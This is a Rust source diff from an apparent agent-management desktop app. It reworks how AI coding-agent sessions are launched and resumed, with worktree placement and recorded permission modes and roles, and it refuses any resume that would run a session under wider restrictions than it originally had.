+/// The rest of [`thread_start`], for every caller that starts a Thread: placement, the launch
+/// and registration. `prompt` is what the agent is started with; `None` starts it waiting, which
+/// is how a handoff starts one, so that a launch failure always means nothing was sent.
+pub(crate) async fn launch_thread(
+    state: &Arc<AppState>,
+    app: &AppHandle,
+    resolved: ResolvedLaunch,
+    mut request: ThreadStartRequest,
+    prompt: Option<String>,
+    announce: bool,
+) -> Result<ThreadStartResponse> {
+    let ResolvedLaunch { profile, runtime } = resolved;
+    // As a resume of a Thread holds it: a handoff of the session's Task lands before the check of
+    // who holds it, or finds this Thread registered and waits for it to end.
+    let _verdict = match request.resume_id {
+        Some(_) => Some(state.verdicts.lock().await),
+        None => None,
+    };
+    let started = start_thread_agent(
+        state,
+        &profile,
+        runtime.as_ref(),
+        &mut request,
+        prompt.clone(),
+    )
+    .await?;
+    // After the launch only because registration needs the window's `AppHandle`.
+    let mut thread = launched_thread(
+        runtime.identity(),
+        started.thread_id,
+        String::new(),
+        request
+            .task_title
+            .unwrap_or_else(|| first_line(prompt.as_deref().unwrap_or_default())),
+        // The composer starts no Task, so its Thread has a Role only where it continues one's.
+        started.role,
+    );
+    thread.launch = Some(started.launch);
+    let mut response = register_launched_thread(
+        state,
+        app,
+        profile,
+        thread,
+        started.placement,
+        started.launched,
+        started.task_hold,
+        announce,
+        false,
+    )
+    .await?;
+    response.attachment_notices = started.attachment_notices;
+    Ok(response)
+}
+
+/// A Thread's agent, started and not yet registered.
+pub struct StartedThread {
+    pub thread_id: ThreadId,
+    pub placement: ThreadPlacement,
+    /// What a resume after a restart starts it again with.
+    pub launch: tervin_core::thread::LaunchRecord,
+    /// The Role of the session it continues, which it is held to; `None` for a new session.
+    pub role: Option<tervin_core::ThreadRole>,
+    pub launched: agent_runtime::runtime::LaunchedSession,
+    pub attachment_notices: Vec<String>,
+    /// The Task's of the session it continues, for the registration to keep.
+    pub task_hold: Option<crate::work::TaskHold>,
+}
+
+/// [`launch_thread`] up to registration: placement, the launch assembled from the profile and
+/// the request, the adapter's launch or resume, and a failed launch's worktree retired. Apart
+/// from it because registration needs a window, so a test starts a real agent through exactly
+/// the code a Thread starts one with.
+pub async fn start_thread_agent(
+    state: &AppState,
+    profile: &AgentProfile,
+    runtime: &dyn agent_runtime::runtime::AgentRuntime,
+    request: &mut ThreadStartRequest,
+    prompt: Option<String>,
+) -> Result<StartedThread> {
+    match_may(
+        state,
+        request.trigger_match,
+        crate::state::MatchAct::StartThread,
+    )?;
+    let continued = match request.resume_id.clone() {
+        None => None,
+        Some(resume_id) => {
+            let store = state.store.clone();
+            let work = state.work.clone();
+            let profile = profile.clone();
+            let mode = request.permission_mode.clone();
+            blocking(move || stored_session(&store, &work, &profile, &resume_id, mode.as_deref()))
+                .await?
+        }
+    };
+    if let Some((stored, hold)) = continued.as_ref().and_then(|c| Some((c, c.hold.as_ref()?))) {
+        crate::work::refuse_beside(state, &hold.task, &stored.ran_as).await?;
+    }
     let thread_id = ThreadId::new();
     let requested_cwd = request
         .cwd
+        .take()
         .unwrap_or_else(|| state.project_root().display().to_string());
 
     // A checkout and up to three git subprocesses, so it does not run on the async
@@ -4531,41 +7772,105 @@ pub async fn thread_start(
         })
         .await?
     };
+    let placement = match placement {
+        ThreadPlacement::Shared { path, .. } if request.read_only => ThreadPlacement::Shared {
+            path,
+            reason: "This Thread checks the change set in this checkout. It was started without \
+                     Claude Code's tools to edit, run a command or start another agent."
+                .to_string(),
+        },
+        placement => placement,
+    };
     let cwd = placement.cwd().display().to_string();
-    let (attachments, attachment_notices) =
-        rebase_attachments(request.attachments, placement.worktree());
+    let (attachments, mut attachment_notices) = rebase_attachments(
+        std::mem::take(&mut request.attachments),
+        placement.worktree(),
+    );
+    // Held until the agent has started, so no restore runs between the two.
+    let (_gate, said) = crate::checkpoints::before_prompt_in_data(
+        state.git.clone(),
+        placement
+            .worktree()
+            .filter(|_| prompt.is_some())
+            .map(|w| w.path.clone()),
+        thread_id.as_str().to_string(),
+        prompt.clone().unwrap_or_default(),
+    )
+    .await;
+    attachment_notices.extend(said);
 
-    let mut config = LaunchConfig::new(thread_id.clone(), cwd.clone());
-    // Named here rather than left to the adapter, which can only see `cwd` — and `cwd`
-    // is the worktree by this point. See [`thread_project`].
-    config.project = thread_project(Path::new(&requested_cwd));
-    config.prompt = Some(request.prompt.clone());
-    config.attachments = attachments;
-    // An empty selection means "whatever the profile or the CLI already chooses",
-    // which is not the same as passing an empty flag value.
-    config.model = request
-        .model
-        .filter(|m| !m.trim().is_empty())
-        .or_else(|| profile.model.clone());
-    config.effort = request.effort.filter(|e| !e.trim().is_empty());
-    config.permission_mode = request
-        .permission_mode
-        .or_else(|| profile.permission_mode.clone());
-    config.task_title = request.task_title.clone();
-    // The profile fully determines identity: ambient account variables are
-    // cleared, then the profile's own applied.
-    config.env = profile.resolved_env();
-    // And which executable runs, so two profiles can drive one adapter against
-    // different installs.
-    config.binary = Some(profile.binary.clone()).filter(|b| !b.trim().is_empty());
-    config.extra_args = profile.args.clone();
-
-    let launched = match match &request.resume_id {
-        Some(id) => runtime.resume(id, config).await,
-        None => runtime.launch(config).await,
-    } {
+    let mut config = thread_launch_config(
+        profile,
+        request,
+        thread_id.clone(),
+        cwd,
+        &requested_cwd,
+        prompt,
+        attachments,
+    );
+    let hold = continued.as_ref().and_then(|c| c.hold.clone());
+    if let Some(continued) = &continued {
+        config.permission_mode = continued.permission_mode.clone();
+    }
+    if let Some(hold) = &hold {
+        hold.apply(&mut config);
+    }
+    let task_id = hold.as_ref().map(|hold| hold.task.clone());
+    let mut launch = launch_record(profile, &config, &placement, task_id, None);
+    if let ThreadPlacement::Shared { path, .. } = &placement {
+        let (git, path) = (state.git.clone(), path.clone());
+        launch.commit = blocking(move || Ok(git.head_commit(&path))).await?;
+    }
+    if let Some(worktree) = placement.worktree() {
+        state
+            .placing
+            .write()
+            .insert(thread_id.clone(), worktree.clone());
+    }
+    let starts = placement.cwd().to_path_buf();
+    state.starting.write().insert(thread_id.clone(), starts);
+    // Asked again, because cutting a worktree takes a while.
+    let launched = match match_acts(
+        state,
+        request.trigger_match,
+        crate::state::MatchAct::StartThread,
+    ) {
+        Err(refused) => Err(refused),
+        Ok(()) => match (&request.resume_id, &continued) {
+            (Some(id), Some(continued)) => {
+                continue_session(state, runtime, id, config, continued).await
+            }
+            (Some(id), None) => runtime
+                .resume(id, config)
+                .await
+                .map(|launched| (launched, None))
+                .map_err(crate::work::launch_error),
+            (None, _) => runtime
+                .launch(config)
+                .await
+                .map(|launched| (launched, None))
+                .map_err(crate::work::launch_error),
+        },
+    };
+    let (launched, unchecked) = match launched {
         Ok(launched) => launched,
+        Err(mut e) if e.code == crate::work::PROCESS_UNCONFIRMED => {
+            // Still held to its Role and Task, and its worktree kept: it may yet act in both.
+            state.starting.write().remove(&thread_id);
+            state.placing.write().remove(&thread_id);
+            let hold = continued.and_then(|c| c.task_hold);
+            state.unseen.lock().extend(hold);
+            if let Some(worktree) = placement.worktree() {
+                let kept = worktree.path.display();
+                e.message
+                    .push_str(&format!(". Its worktree {kept} is kept."));
+            }
+            return Err(e);
+        }
         Err(e) => {
+            state.starting.write().remove(&thread_id);
+            state.release_hold(&thread_id);
+            state.placing.write().remove(&thread_id);
             // A worktree for a Thread that never started is an empty checkout nobody
             // will ever look at. It is clean by construction, so this is the one
             // removal that cannot destroy work.
@@ -4574,10 +7879,448 @@ pub async fn thread_start(
                 let worktree = worktree.clone();
                 let _ = blocking(move || Ok(retire_worktree(&git, &worktree))).await;
             }
-            return Err(CommandError::new("launch", e));
+            return Err(e);
         }
     };
+    attachment_notices.extend(unchecked);
+    // A continued session's own, which it was just put back in, and not the one it was loaded in.
+    launch.continues = continued.as_ref().and_then(|c| c.continues.clone());
+    launch.reported_mode = continued
+        .as_ref()
+        .and_then(|c| c.thread.launch.as_ref()?.reported_mode.clone())
+        .or_else(|| launched.session.session_metadata().reported_mode);
+    Ok(StartedThread {
+        thread_id,
+        placement,
+        launch,
+        role: continued.as_ref().and_then(|c| c.thread.role.clone()),
+        task_hold: continued.and_then(|c| c.task_hold),
+        launched,
+        attachment_notices,
+    })
+}
 
+/// A session Tervin launched, about to be continued under a new Thread.
+struct StoredSession {
+    thread: tervin_core::thread::Thread,
+    permission_mode: Option<String>,
+    hold: Option<StoredHold>,
+    task_hold: Option<crate::work::TaskHold>,
+    /// Every Thread the session ran as, and each it went on from.
+    ran_as: Vec<ThreadId>,
+    /// [`tervin_core::thread::LaunchRecord::continues`], for the Thread it goes on as.
+    continues: Option<ThreadId>,
+}
+
+/// What a session named by `resume_id` was launched with, or `None` for one Tervin did not
+/// launch: seen in a pane, or in no record. Refuses where the record cannot say, and where the
+/// request would run it as something else (#718). **Blocking**: the store and the board.
+fn stored_session(
+    store: &block_engine::Store,
+    work: &tervin_work::Store,
+    profile: &AgentProfile,
+    resume_id: &str,
+    mode: Option<&str>,
+) -> Result<Option<StoredSession>> {
+    // Claude Code and Codex also read a session's name here, which no record is looked up by.
+    if !is_session_token(&profile.runtime_id, resume_id) {
+        return Err(CommandError::new(
+            "resume_no_session",
+            format!(
+                "`{}` is not a session id {} issues, so Tervin cannot tell which session it is \
+                 or what that one was restricted to. Give the session's own id.",
+                resume_id.escape_debug(),
+                profile.name
+            ),
+        ));
+    }
+    // A Role's record holds whichever adapter opens the session: two can drive one program. Any
+    // other record is this runtime's alone, as a short id may be another agent's too.
+    let mut ran = store.threads_of_session(resume_id)?;
+    ran.retain(|t| t.role.is_some() || t.agent.runtime_id == profile.runtime_id);
+    // A newer Thread with no Role does not take the session out of one.
+    if ran.iter().any(|t| t.role.is_some()) {
+        ran.retain(|t| t.role.is_some());
+    }
+    let held =
+        |t: &tervin_core::thread::Thread| t.role.as_ref().map(|r| (r.permission, r.tools.clone()));
+    let mode_of =
+        |t: &tervin_core::thread::Thread| t.launch.as_ref().map(|l| l.permission_mode.clone());
+    let modes: std::collections::BTreeSet<_> = ran.iter().filter_map(mode_of).collect();
+    // Only where none was asked for does the reported one decide. A Thread with none on record
+    // disagrees with nothing.
+    let mut reported = modes_reported(&ran);
+    if modes.len() > 1
+        || (reported.len() > 1 && modes.contains(&None))
+        || ran.windows(2).any(|two| held(&two[0]) != held(&two[1]))
+    {
+        return Err(CommandError::new(
+            "resume_ambiguous",
+            "Tervin has more than one Thread on record for this session, and they ran with \
+             different restrictions, so it does not choose between them. Resume the Thread you \
+             mean, or launch its Task again from the board.",
+        ));
+    }
+    let ran_as: Vec<ThreadId> = ran
+        .iter()
+        .flat_map(|t| {
+            let under = t.launch.as_ref().and_then(|l| l.continues.clone());
+            std::iter::once(t.id.clone()).chain(under)
+        })
+        .collect();
+    // The last of equals, which is the newest.
+    let Some(mut thread) = ran.into_iter().max_by_key(|t| {
+        let task = t.launch.as_ref().is_some_and(|l| l.task_id.is_some());
+        (task, t.launch.is_some())
+    }) else {
+        return Ok(None);
+    };
+    if let Some(launch) = &mut thread.launch {
+        launch.reported_mode = launch.reported_mode.take().or_else(|| reported.pop_first());
+    }
+    let Some(launch) = thread.launch.clone() else {
+        if thread.role.is_none() && thread.pane_id.is_some() {
+            return Ok(None);
+        }
+        return Err(CommandError::new(
+            "resume_unrecorded",
+            "Tervin has no record of what this session was restricted to, so it does not \
+             continue it: it was stopped, ran in a container, a Grill or a Clarify, or is older than \
+             the record. Launch its Task again from the board, or start a new Thread.",
+        ));
+    };
+    // Its arguments and its account are part of what it ran as, whatever its mode.
+    if execution_identity(profile) != launch.identity {
+        return Err(CommandError::new(
+            "resume_profile_changed",
+            format!(
+                "Tervin has this session on record under profile `{}`, and `{}` does not run \
+                 as that one did (its program, arguments, environment or secrets), so it is not \
+                 continued under it. Continue it under the profile it ran under, or start a new \
+                 Thread.",
+                launch.profile_id, profile.name
+            ),
+        ));
+    }
+    // Refused rather than replaced: Tervin cannot order two modes, and a session wider than was
+    // asked for is as wrong as one wider than it ran.
+    let ran_in = mode_on_record(&launch);
+    if mode.is_some() && mode != ran_in {
+        return Err(CommandError::new(
+            "resume_mode",
+            format!(
+                "This session is on record in {}, and is continued in no other. Leave the mode out to \
+                 continue it, or start a new Thread.",
+                match ran_in {
+                    Some(mode) => format!("mode `{mode}`"),
+                    None => "its runtime's default mode".into(),
+                }
+            ),
+        ));
+    }
+    let hold = stored_hold(work, &thread, &launch)?;
+    let task_hold = hold
+        .as_ref()
+        .map(|hold| crate::work::hold_task(work, &hold.task))
+        .transpose()?;
+    // After the lock, so no other Tervin hands the Task on in between.
+    let continues = match &hold {
+        Some(hold) => task_held_by_session(store, work, &hold.task, &ran_as)?,
+        None => None,
+    };
+    Ok(Some(StoredSession {
+        task_hold,
+        ran_as,
+        continues,
+        permission_mode: launch.permission_mode,
+        thread,
+        hold,
+    }))
+}
+
+/// Which of a session's Threads (`ran_as`) its Task is held under, refusing where another Thread
+/// holds it: the agent the Task was handed to is at work on it, and this session's would be a second
+/// (#844). `None` where nobody holds the Task, which leaves nobody to work beside.
+fn task_held_by_session(
+    store: &block_engine::Store,
+    work: &tervin_work::Store,
+    task: &tervin_core::TaskId,
+    ran_as: &[ThreadId],
+) -> Result<Option<ThreadId>> {
+    let unreadable = |e| CommandError::new("board_unreadable", e);
+    let Some(task) = work.task(task).map_err(unreadable)? else {
+        return Ok(None);
+    };
+    let (holder, whose) = if let Some(holder) = &task.thread_id {
+        if ran_as.contains(holder) {
+            return Ok(Some(holder.clone()));
+        }
+        let agent = store
+            .get_thread(holder)?
+            .map(|t| t.role.map_or(t.agent.display_name, |role| role.name));
+        // A launch that did not get as far as a Thread, or one since forgotten.
+        let whose = agent.map_or_else(|| "another".to_string(), |name| format!("{name}'s"));
+        (format!("held by {whose} Thread now"), "that Thread")
+    } else {
+        // Nobody picked from it yet, so the Task names no Thread and its lanes hold it.
+        let open = work.arena(&task.id).map_err(unreadable)?;
+        let Some(arena) = open.filter(|arena| arena.closed_at.is_none()) else {
+            return Ok(None);
+        };
+        if let Some(lane) = arena.lanes.iter().find(|l| ran_as.contains(&l.thread_id)) {
+            return Ok(Some(lane.thread_id.clone()));
+        }
+        ("held by the lanes of its arena now".to_string(), "a lane")
+    };
+    Err(CommandError::new(
+        "resume_task_held",
+        format!(
+            "This session worked on {}, which is {holder}, so it is not continued: two agents would \
+             change one Task's work. Go on in {whose}, or start a new Thread.",
+            task.key
+        ),
+    ))
+}
+
+/// Resume a session Tervin launched under a new Thread: held before the agent exists, and sent
+/// its prompt only once its adapter reports the mode it ran in, which an agent may load it out of.
+async fn continue_session(
+    state: &AppState,
+    runtime: &dyn agent_runtime::runtime::AgentRuntime,
+    resume_id: &str,
+    mut config: LaunchConfig,
+    continued: &StoredSession,
+) -> Result<(agent_runtime::runtime::LaunchedSession, Option<String>)> {
+    if let Some(hold) = &continued.hold {
+        state
+            .hold_to(
+                &config.thread_id,
+                hold.level,
+                hold.task.clone(),
+                hold.role.clone(),
+            )
+            .map_err(|e| CommandError::new("board_unreadable", e))?;
+    }
+    let prompt = config.prompt.take();
+    let attachments = std::mem::take(&mut config.attachments);
+    let launched = runtime
+        .resume(resume_id, config)
+        .await
+        .map_err(crate::work::launch_error)?;
+    let ready = async {
+        let unchecked = resumed_as_launched(&continued.thread, launched.session.as_ref())
+            .await
+            .map_err(|why| CommandError::new("resume_mode", why))?;
+        let prompt = prompt.unwrap_or_default();
+        if prompt.trim().is_empty() && attachments.is_empty() {
+            return Ok(unchecked);
+        }
+        let sent =
+            agent_runtime::runtime::dispatch_prompt(launched.session.as_ref(), prompt, attachments);
+        match tokio::time::timeout(agent_runtime::runtime::FIRST_PROMPT, sent).await {
+            Ok(sent) => sent
+                .map(|_| unchecked)
+                .map_err(|e| CommandError::new("launch", e)),
+            Err(_) => Err(CommandError::new(
+                "launch",
+                format!(
+                    "The agent did not take the first prompt within {}s, so it was stopped. It may \
+                     have read some of it.",
+                    agent_runtime::runtime::FIRST_PROMPT.as_secs()
+                ),
+            )),
+        }
+    }
+    .await;
+    match ready {
+        Ok(unchecked) => Ok((launched, unchecked)),
+        // Waited for, because the caller then lets go of its hold and its worktree.
+        Err(e) => Err(match launched.session.shutdown_and_wait().await {
+            Ok(()) => e,
+            Err(why) => CommandError::new(
+                crate::work::PROCESS_UNCONFIRMED,
+                format!(
+                    "{} Its process could not be confirmed ended: {why}",
+                    e.message
+                ),
+            ),
+        }),
+    }
+}
+
+/// What a stored Thread's agent is held to when its session goes on.
+#[derive(Clone)]
+struct StoredHold {
+    level: tervin_core::PermissionLevel,
+    task: tervin_core::TaskId,
+    role: Option<crate::state::RoleHold>,
+    token_limited: bool,
+}
+
+impl StoredHold {
+    /// What an adapter reads of it: Codex's sandbox is chosen from these, and one with no gate
+    /// refuses on them.
+    fn apply(&self, config: &mut LaunchConfig) {
+        config.permission_level = self.level;
+        config.role_tools = self.role.as_ref().map(|role| role.tools.clone());
+        config.token_limited = self.token_limited;
+    }
+}
+
+/// The hold a Thread was launched under, from its own record and never the board's Role as it
+/// is now. `None` for a Thread launched for no Task, which had none; a Role whose tools or Task
+/// are not on record is refused, since going on would be wider than it may have run.
+fn stored_hold(
+    work: &tervin_work::Store,
+    thread: &tervin_core::thread::Thread,
+    launch: &tervin_core::thread::LaunchRecord,
+) -> Result<Option<StoredHold>> {
+    let role = match &thread.role {
+        None => None,
+        Some(role) => match (&role.tools, &launch.task_id) {
+            (Some(tools), Some(_)) => Some(crate::state::RoleHold {
+                id: role.id.as_str().to_string(),
+                name: role.name.clone(),
+                tools: tools.clone(),
+            }),
+            _ => {
+                return Err(CommandError::new(
+                    "resume_unrecorded",
+                    format!(
+                        "This session ran under the {} role, and Tervin's record does not say \
+                         all that role held it to, so it does not continue it unheld. Launch its \
+                         Task again from the board.",
+                        role.name
+                    ),
+                ))
+            }
+        },
+    };
+    let Some(task) = launch.task_id.clone() else {
+        return Ok(None);
+    };
+    let token_limited = work
+        .token_use(&task)
+        .map_err(|e| CommandError::new("board_unreadable", e))?
+        .is_some_and(|tokens| tokens.limit.is_some());
+    // Codex reports the conversation's whole total, which after a resume includes what
+    // was already counted against the Task, and nothing tells the two apart.
+    if token_limited && thread.agent.runtime_id == "codex" {
+        return Err(CommandError::new(
+            "resume_token_limit",
+            "Codex reports the whole conversation's tokens, so after a resume Tervin \
+             could not tell what was already counted against this Task's token limit \
+             from what is new. Take the limit off the Task to resume it.",
+        ));
+    }
+    Ok(Some(StoredHold {
+        level: thread
+            .role
+            .as_ref()
+            .map(|r| r.permission)
+            .unwrap_or_default(),
+        task,
+        role,
+        token_limited,
+    }))
+}
+
+/// What a launch was started with, as a resume will need it: the config the adapter got, not
+/// the profile's defaults now.
+pub fn launch_record(
+    profile: &AgentProfile,
+    config: &LaunchConfig,
+    placement: &ThreadPlacement,
+    task_id: Option<tervin_core::TaskId>,
+    port: Option<u16>,
+) -> tervin_core::thread::LaunchRecord {
+    tervin_core::thread::LaunchRecord {
+        profile_id: profile.id.clone(),
+        identity: execution_identity(profile),
+        model: config.model.clone(),
+        effort: config.effort.clone(),
+        permission_mode: config.permission_mode.clone(),
+        reported_mode: None,
+        project: config.project.clone(),
+        repo: placement.worktree().map(|w| w.repo.display().to_string()),
+        commit: None,
+        tier: match placement {
+            ThreadPlacement::Isolated { tier, .. } => *tier,
+            ThreadPlacement::Shared { .. } => tervin_core::Isolation::Worktree,
+        },
+        task_id,
+        port,
+        continues: None,
+    }
+}
+
+/// What a Thread is launched with, from its profile and its request.
+fn thread_launch_config(
+    profile: &AgentProfile,
+    request: &ThreadStartRequest,
+    thread_id: ThreadId,
+    cwd: String,
+    requested_cwd: &str,
+    prompt: Option<String>,
+    attachments: Vec<Attachment>,
+) -> LaunchConfig {
+    let mut config = LaunchConfig::new(thread_id, cwd);
+    // Named here rather than left to the adapter, which can only see `cwd` — and `cwd`
+    // is the worktree by this point. See [`thread_project`].
+    config.project = thread_project(Path::new(requested_cwd));
+    config.prompt = prompt;
+    config.attachments = attachments;
+    // An empty selection means "whatever the profile or the CLI already chooses",
+    // which is not the same as passing an empty flag value.
+    config.model = request
+        .model
+        .clone()
+        .filter(|m| !m.trim().is_empty())
+        .or_else(|| profile.model.clone());
+    config.effort = request.effort.clone().filter(|e| !e.trim().is_empty());
+    config.permission_mode = request
+        .permission_mode
+        .clone()
+        .or_else(|| profile.permission_mode.clone());
+    config.task_title = request.task_title.clone();
+    // The profile fully determines identity: ambient account variables are
+    // cleared, then the profile's own applied.
+    config.env = profile.resolved_env();
+    config
+        .env
+        .extend(crate::drive::thread_env(config.thread_id.as_str()));
+    // And which executable runs, so two profiles can drive one adapter against
+    // different installs.
+    config.binary = Some(profile.binary.clone()).filter(|b| !b.trim().is_empty());
+    config.extra_args = profile.args.clone();
+    if request.read_only {
+        config.disallowed_tools = agent_runtime::claude::read_only_disallowed();
+    }
+    config.with_agent_marker(&profile.runtime_id)
+}
+
+/// The common owner of a launched session: confinement, persistence, raw bodies,
+/// Block bridging and UI events must stay identical for composer and Board launches, and for a
+/// resume of either.
+#[allow(
+    clippy::too_many_arguments,
+    reason = "The launch paths and a resume hand the same observed runtime facts to one registration owner."
+)]
+pub(crate) async fn register_launched_thread(
+    state: &Arc<AppState>,
+    app: &AppHandle,
+    profile: agent_runtime::profile::AgentProfile,
+    mut thread: tervin_core::thread::Thread,
+    placement: ThreadPlacement,
+    launched: agent_runtime::runtime::LaunchedSession,
+    task_hold: Option<crate::work::TaskHold>,
+    announce: bool,
+    resumed: bool,
+) -> Result<ThreadStartResponse> {
+    let identity = thread.agent.clone();
+    let thread_id = thread.id.clone();
+    let title = thread.task_title.clone();
+    let cwd = placement.cwd().display().to_string();
     // Registered only once the agent is running, and before the first event can
     // arrive. This is what widens the project confinement, so an entry that stands
     // for no live Thread would be a standing grant to a directory nothing is using.
@@ -4587,23 +8330,17 @@ pub async fn thread_start(
             .write()
             .insert(thread_id.clone(), worktree.clone());
     }
+    state.placing.write().remove(&thread_id);
 
-    // Persist the Thread so it survives a restart.
-    let mut thread = tervin_core::thread::Thread::new(
-        runtime.identity(),
-        cwd.clone(),
-        request
-            .task_title
-            .unwrap_or_else(|| first_line(&request.prompt)),
-    );
-    thread.id = thread_id.clone();
+    // Persist the Thread so it survives a restart. A resumed Thread's row is its stored one,
+    // so its title, history and counts are kept.
+    thread.cwd.clone_from(&cwd);
     thread.state = tervin_core::ThreadState::Starting;
+    thread.updated_at = tervin_core::now();
     // Recorded on the Thread itself, so a restart can still say where a kept
     // worktree came from. Both fields already existed and were never filled.
     thread.worktree = placement.worktree().map(|w| w.path.display().to_string());
     thread.git_branch = placement.worktree().map(|w| w.branch.clone());
-    let _ = state.store.upsert_thread(&thread);
-
     let capabilities = launched.session.capabilities();
     let permissions = launched.session.permissions();
 
@@ -4611,13 +8348,66 @@ pub async fn thread_start(
     // handed to the registry, because it can only be taken once.
     let mut raw_rx = launched.session.take_raw_stream();
 
+    // A window can ask for runtime metadata as soon as the launch announcement
+    // arrives. Own the session before publishing it or draining its first event, and before
+    // the wait on the database: what it has reported is looked up here to hold it to its
+    // Task's token limit.
+    state.threads.write().insert(
+        thread_id.clone(),
+        ThreadRuntime {
+            // Box to Arc so handles can be taken without holding the lock.
+            session: Arc::from(launched.session),
+            profile_id: profile.id.clone(),
+            runtime_id: profile.runtime_id.clone(),
+            identity: identity.clone(),
+            placement: placement.clone(),
+            task_hold,
+        },
+    );
+    state.starting.write().remove(&thread_id);
+
+    let persistence_problem = {
+        let store = state.store.clone();
+        let saved = thread.clone();
+        blocking(move || {
+            if !resumed {
+                return store.upsert_thread(&saved).map_err(CommandError::from);
+            }
+            // In place, not the row read before the resume, so a rename since stands.
+            if !store.thread_exists(&saved.id)? {
+                return Err(CommandError::new(
+                    "no_such_thread",
+                    "This Thread was forgotten while it was resuming.",
+                ));
+            }
+            Ok(store.set_thread_state(&saved.id, tervin_core::ThreadState::Starting)?)
+        })
+        .await
+        .err()
+    };
+
+    if announce || persistence_problem.is_some() {
+        // Even a composer launch must be announced when its response will be an
+        // error: otherwise the running session would have no control in the UI.
+        // Registration reaches every window before events. The payload is the same
+        // observed runtime metadata a normal thread_start response carries.
+        let _ = app.emit(
+            "thread://launched",
+            serde_json::json!({
+                "thread_id":thread_id, "profile_id":profile.id, "runtime_id":profile.runtime_id,
+                "capabilities":capabilities, "permissions":permissions, "placement":placement,
+                "attachment_notices":[], "task_title":title, "cwd":cwd, "role":thread.role,
+            }),
+        );
+    }
+
     // Drain the event stream into the store and on to the UI.
     {
         let store = state.store.clone();
         // The whole state, not just the store: the Block bridge holds the command
         // currently open for this Thread. `State<'_, _>` cannot cross into the task, so
         // the inner `Arc` is cloned out first.
-        let app_state = state.inner().clone();
+        let app_state = state.clone();
         let app = app.clone();
         let thread_id = thread_id.clone();
         // What a notification about this Thread calls it. Taken here, where it is
@@ -4626,18 +8416,16 @@ pub async fn thread_start(
         let task_title = thread.task_title.clone();
         let mut events = launched.events;
         tokio::spawn(async move {
-            // Pointer to body, for events not yet seen. The runtime sends a payload
-            // before the event that references it, so this is normally empty or
-            // holds one entry; it is drained on the way past rather than by its own
-            // task, which would race the event it belongs to.
-            let mut bodies: std::collections::HashMap<String, String> =
-                std::collections::HashMap::new();
+            let mut bodies = agent_runtime::runtime::RawBodies::default();
 
-            while let Some(event) = events.recv().await {
-                if let Some(rx) = raw_rx.as_mut() {
-                    while let Ok((pointer, body)) = rx.try_recv() {
-                        bodies.insert(pointer, body);
-                    }
+            // A resumed runtime counts its raw bodies from one again under the same Thread, so
+            // each resume's pointers are its own, and an earlier event's body is not replaced.
+            let resumed_as =
+                resumed.then(|| uuid::Uuid::new_v4().simple().to_string()[..8].to_string());
+            while let Some(mut event) = events.recv().await {
+                let body = raw_rx.as_mut().and_then(|raws| bodies.take(raws, &event));
+                if let (Some(nonce), Some(raw)) = (&resumed_as, event.raw.as_mut()) {
+                    raw.pointer = format!("{}@{nonce}", raw.pointer);
                 }
                 let _ = app.emit("thread://event", &event);
 
@@ -4645,8 +8433,58 @@ pub async fn thread_start(
                 // becomes a Block — searchable and bookmarkable with the rest of your
                 // history rather than only a row on this timeline.
                 let update = app_state.agent_blocks.observe(&thread_id, &event);
-                if update.started.is_some() || update.finished.is_some() {
-                    crate::agent_blocks::apply(&store, &app, update);
+                if update.started.is_some()
+                    || update.finished.is_some()
+                    || !update.abandoned.is_empty()
+                {
+                    let (store, app) = (store.clone(), app.clone());
+                    let watch = app_state.blocks.clone();
+                    let host = app_state.clone();
+                    let recorder = Arc::clone(&app_state.recorder);
+                    let thread = thread_id.clone();
+                    let mut update = update;
+                    let restores = crate::checkpoints::restores();
+                    off_the_loop("recording an agent's command as a Block", move || {
+                        // The call's decision was queued before the host heard it, so it is
+                        // written before its Run reads it (#303). One the audit does not hold
+                        // (still queued, or refused by SQLite) leaves the call with no Run
+                        // rather than one saying nothing decided it.
+                        if let Some(call) = &update.finished_call {
+                            if !recorder.settle(std::time::Duration::from_secs(5))
+                                || recorder.rows().unrecorded_call(&thread, call)
+                            {
+                                tracing::warn!(
+                                    "an agent's command was not recorded in the ledger: the \
+                                     decision made for it is not in the audit log"
+                                );
+                                update.finished_call = None;
+                            }
+                        }
+                        if let Some(block) =
+                            crate::agent_blocks::apply(&store, &watch, &app, update)
+                        {
+                            crate::checkpoints::after_block(&host, &app, &block, restores);
+                            tell_the_card(&host, &app, &thread);
+                        }
+                    })
+                    .await;
+                }
+
+                if matches!(
+                    event.payload,
+                    tervin_core::EventPayload::ThreadStarted {
+                        resume_id: Some(_),
+                        ..
+                    }
+                ) {
+                    let (store, thread_id, event) =
+                        (store.clone(), thread_id.clone(), event.clone());
+                    let _ = tokio::task::spawn_blocking(move || {
+                        if let Err(e) = keep_session_id(&store, &thread_id, &event) {
+                            tracing::warn!("could not keep a Thread's session id: {e}");
+                        }
+                    })
+                    .await;
                 }
 
                 // `announces_state` rather than a match on `ThreadState`: the payload
@@ -4655,73 +8493,143 @@ pub async fn thread_start(
                 // heard was the working state before it. The Deck then showed a finished
                 // agent as still running, and no completion ever reached a notification.
                 if let Some(state) = event.payload.announces_state() {
-                    // Also to disk. The row is written once by `thread_start` and was
-                    // never written again, so every Thread on disk said `starting`
-                    // however far it got — and the window that reads them back listed
-                    // nine finished agents as working. One answer, two destinations.
-                    if let Err(e) = store.set_thread_state(&thread_id, state) {
-                        tracing::warn!("could not persist thread state: {e}");
-                    }
-                    let state = &state;
-                    let _ = app.emit(
-                        "thread://state",
-                        serde_json::json!({
-                            "threadId": thread_id.as_str(),
-                            "state": state,
-                            "label": state.label(),
-                        }),
-                    );
-                    // The agent has stopped, and the person who started it may be in
-                    // another application. `notify_thread_end` returns immediately for
-                    // every state that is not terminal, so this is one comparison on the
-                    // path every state change takes.
-                    notify_thread_end(
-                        &thread_id,
-                        *state,
-                        Some(&task_title),
-                        app_state.notification_prefs(),
-                    );
+                    let (store, app, app_state) = (store.clone(), app.clone(), app_state.clone());
+                    let (thread_id, task_title) = (thread_id.clone(), task_title.clone());
+                    // Off the worker: a write that waits on another process's lock would
+                    // keep this one from carrying a denial to an agent (#442).
+                    off_the_loop("recording a Thread's state", move || {
+                        // Also to disk. The row is written once by `thread_start` and was
+                        // never written again, so every Thread on disk said `starting`
+                        // however far it got — and the window that reads them back listed
+                        // nine finished agents as working. One answer, two destinations.
+                        if let Err(e) = store.set_thread_state(&thread_id, state) {
+                            tracing::warn!("could not persist thread state: {e}");
+                        }
+                        let _ = app.emit(
+                            "thread://state",
+                            serde_json::json!({
+                                "threadId": thread_id.as_str(),
+                                "state": state,
+                                "label": state.label(),
+                            }),
+                        );
+                        // The agent has stopped, and the person who started it may be in
+                        // another application. `notify_thread_end` returns immediately for
+                        // every state that is not terminal, so this is one comparison on the
